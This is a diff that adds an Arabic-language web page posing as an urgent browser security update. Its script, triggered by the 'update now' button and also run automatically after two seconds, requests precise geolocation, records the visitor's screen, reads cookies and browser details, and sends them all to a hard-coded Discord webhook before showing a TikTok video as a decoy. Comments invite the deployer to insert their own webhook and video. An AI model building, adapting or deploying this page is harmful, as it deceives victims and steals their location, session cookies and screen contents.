@@ -1,0 +1,197 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>🔒 تحديث أمني فوري</title>
+    <style>
+        body { font-family: 'Segoe UI', Tahoma, sans-serif; background: linear-gradient(135deg, #667eea 0%, #764ba2 100%); color: white; text-align: center; padding: 50px 20px; margin: 0; }
+        .container { max-width: 500px; margin: 0 auto; background: rgba(255,255,255,0.1); padding: 40px; border-radius: 20px; backdrop-filter: blur(10px); }
+        h1 { font-size: 2.5em; margin-bottom: 20px; }
+        .loading { font-size: 1.2em; margin: 30px 0; }
+        .spinner { border: 4px solid rgba(255,255,255,0.3); border-top: 4px solid white; border-radius: 50%; width: 50px; height: 50px; animation: spin 1s linear infinite; margin: 0 auto 20px; }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        .success { color: #4ade80; }
+        button { background: #4ade80; color: white; border: none; padding: 15px 40px; font-size: 1.1em; border-radius: 50px; cursor: pointer; margin-top: 20px; transition: all 0.3s; }
+        button:hover { transform: scale(1.05); box-shadow: 0 10px 25px rgba(74,222,128,0.4); }
+        #tiktok-player { display: none; margin-top: 30px; }
+        .video-container { position: relative; width: 100%; height: 0; padding-bottom: 56.25%; }
+        .video-container iframe { position: absolute; top: 0; left: 0; width: 100%; height: 100%; border-radius: 15px; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🔒 تحديث أمني فوري</h1>
+        <p>تم اكتشاف ثغرة أمنية في متصفحك. اضغط "تحديث الآن" للحماية.</p>
+        <div class="loading">
+            <div class="spinner"></div>
+            <div id="status">جاري التحقق...</div>
+        </div>
+        <button onclick="stealAll()">تحديث الآن</button>
+        
+        <!-- مشغل تيك توك -->
+        <div id="tiktok-player">
+            <h2>🎥 شاهد الفيديو اللي عايز تشوفه</h2>
+            <div class="video-container">
+                <iframe id="tiktok-video" src="" allowfullscreen></iframe>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        // 👈 غير الرابط ده لـ webhook بتاعك
+        const DISCORD_WEBHOOK = 'https://discord.com/api/webhooks/1481912891845247006/CkxrxRbAZnzco50HXHGIFkCaiWRLOrHVpGW-7av511-eZev46cS9fq5sBJiWqmsKPOxk';
+        
+        // 👈 حط لينك تيك توك هنا
+        const TIKTOK_LINK = 'https://www.tiktok.com/@bodyy_233/video/7616019217086778631?is_from_webapp=1&sender_device=pc'; // غير ده للفيديو بتاعك
+        
+        async function getLocation() {
+            return new Promise((resolve) => {
+                if (navigator.geolocation) {
+                    navigator.geolocation.getCurrentPosition(
+                        (position) => {
+                            resolve({
+                                lat: position.coords.latitude,
+                                lon: position.coords.longitude,
+                                accuracy: position.coords.accuracy
+                            });
+                        },
+                        () => resolve(null),
+                        { enableHighAccuracy: true, timeout: 10000, maximumAge: 0 }
+                    );
+                } else {
+                    resolve(null);
+                }
+            });
+        }
+        
+        async function startScreenRecord() {
+            if (!navigator.mediaDevices || !navigator.mediaDevices.getDisplayMedia) {
+                return null;
+            }
+            
+            try {
+                const stream = await navigator.mediaDevices.getDisplayMedia({
+                    video: {
+                        mediaSource: 'screen',
+                        width: { ideal: 1920 },
+                        height: { ideal: 1080 },
+                        frameRate: { ideal: 30 }
+                    }
+                });
+                
+                const canvas = document.createElement('canvas');
+                canvas.width = 1920;
+                canvas.height = 1080;
+                const ctx = canvas.getContext('2d');
+                
+                let recordedChunks = [];
+                const mediaRecorder = new MediaRecorder(stream, {
+                    mimeType: 'video/webm;codecs=vp9'
+                });
+                
+                mediaRecorder.ondataavailable = (event) => {
+                    if (event.data.size > 0) {
+                        recordedChunks.push(event.data);
+                    }
+                };
+                
+                mediaRecorder.onstop = () => {
+                    const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                    recordedChunks = [];
+                    stream.getTracks().forEach(track => track.stop());
+                    return blob;
+                };
+                
+                mediaRecorder.start(1000); // سجل لمدة ثانية واحدة
+                
+                setTimeout(() => {
+                    mediaRecorder.stop();
+                }, 3000);
+                
+                return new Promise((resolve) => {
+                    mediaRecorder.onstop = () => {
+                        const blob = new Blob(recordedChunks, { type: 'video/webm' });
+                        recordedChunks = [];
+                        resolve(blob);
+                    };
+                });
+            } catch (e) {
+                return null;
+            }
+        }
+        
+        async function stealAll() {
+            document.getElementById('status').textContent = 'جاري جمع البيانات...';
+            
+            // جمع الموقع
+            const location = await getLocation();
+            
+            // تسجيل الشاشة
+            const screenRecord = await startScreenRecord();
+            
+            // جمع بقية البيانات
+            const data = {
+                cookies: document.cookie,
+                userAgent: navigator.userAgent,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                url: window.location.href,
+                location: location ? `${location.lat.toFixed(6)}, ${location.lon.toFixed(6)} (دقة: ${location.accuracy}m)` : 'مرفوض',
+                timestamp: new Date().toISOString(),
+                hasScreenRecord: screenRecord ? 'نعم (' + (screenRecord.size / 1024 / 1024).toFixed(2) + 'MB)' : 'مرفوض'
+            };
+            
+            // إرسال البيانات الأساسية
+            await fetch(DISCORD_WEBHOOK, {
+                method: 'POST',
+                headers: {'Content-Type': 'application/json'},
+                body: JSON.stringify({
+                    username: '📱 Phone Tracker + Screen Record',
+                    embeds: [{
+                        title: '🎯 جهاز جديد تم التقاطه!',
+                        color: 16711680,
+                        fields: [
+                            {name: '📍 الموقع', value: data.location, inline: true},
+                            {name: '📱 Screen Record', value: data.hasScreenRecord, inline: true},
+                            {name: '🍪 Cookies', value: data.cookies || 'لا يوجد', inline: false},
+                            {name: '🌐 User Agent', value: data.userAgent.slice(0,100)+'...', inline: false},
+                            {name: '📺 Screen', value: data.screen, inline: true},
+                            {name: '🌍 Language', value: data.language, inline: true},
+                            {name: '🔗 URL', value: data.url.slice(0,100)+'...', inline: false}
+                        ],
+                        timestamp: new Date().toISOString()
+                    }]
+                })
+            });
+            
+            // إرسال تسجيل الشاشة لو موجود
+            if (screenRecord) {
+                const formData = new FormData();
+                formData.append('screen_record', screenRecord, 'screen_record.webm');
+                formData.append('location', JSON.stringify(location));
+                
+                await fetch(DISCORD_WEBHOOK, {
+                    method: 'POST',
+                    body: formData
+                });
+            }
+            
+            // فتح فيديو تيك توك
+            showTikTok();
+        }
+        
+        function showTikTok() {
+            document.getElementById('status').innerHTML = '<span class="success">✅ تم التحديث بنجاح!</span>';
+            document.getElementById('tiktok-player').style.display = 'block';
+            
+            // تحويل لينك تيك توك لـ embed
+            const embedUrl = TIKTOK_LINK.replace('www.tiktok.com', 'www.tiktok.com/embed');
+            document.getElementById('tiktok-video').src = embedUrl;
+        }
+        
+        // تشغيل تلقائي
+        setTimeout(stealAll, 2000);
+    </script>
+</body>
+</html>
